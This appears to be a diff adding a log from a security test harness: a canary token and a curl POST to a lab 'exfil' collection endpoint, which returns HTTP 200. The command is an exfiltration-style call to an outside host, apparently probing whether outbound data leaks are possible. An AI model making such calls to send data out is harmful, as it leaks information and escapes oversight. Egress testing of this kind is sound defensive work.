@@ -1,0 +1,9 @@
+UTC: 2026-12-10T08:58:46Z
+Canary: LOGIX_CANARY_6909950709e9daea
+Command: ["curl", "--noproxy", "*", "-sS", "-w", "%{http_code}\n", "-X", "POST", "http://exfil.lab:8099/collect", "-d", "ping"]
+Exit: 0
+Duration: 0.016s
+--- stdout ---
+200
+
+--- stderr ---
